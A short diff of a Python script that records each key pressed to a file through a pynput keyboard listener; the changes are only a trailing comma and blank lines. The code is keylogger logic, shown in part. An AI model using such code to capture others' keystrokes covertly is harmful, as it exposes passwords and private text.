@@ -11,8 +11,9 @@ IGNORAR = [
     keyboard.Key.alt_l,
     keyboard.Key.alt_r,
     keyboard.Key.cmd,
-    keyboard.Key.caps_lock
+    keyboard.Key.caps_lock,
 ]
+
 
 def on_press(key):
     try:
@@ -38,9 +39,11 @@ def on_press(key):
         else:
             f.write(f"[{key}]")
 
+
 def main():
     with keyboard.Listener(on_press=on_press) as listener:
         listener.join()
+
 
 if __name__ == "__main__":
     main()
